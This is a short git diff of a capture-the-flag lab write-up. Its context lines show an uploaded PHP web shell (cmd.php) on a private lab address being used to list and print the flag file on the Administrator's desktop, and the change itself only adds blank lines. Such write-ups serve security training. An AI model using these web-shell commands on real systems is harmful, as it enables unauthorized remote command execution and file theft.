@@ -105,6 +105,8 @@ Obtain the greatest privilege and locate the flag.
 <img width="775" height="100" alt="image" src="https://github.com/user-attachments/assets/42feb23e-22d7-4cfe-8466-29f96e5aa345" />
 
 ?cmd=dir C:\Users\Administrator\Desktop
+
+
 http://10.150.150.11/upload/11/cmd.php?cmd=type C:\Users\Administrator\Desktop\FLAG1.txt
 
 <img width="773" height="493" alt="image" src="https://github.com/user-attachments/assets/00c71610-612f-451d-81ae-5467405617dc" />
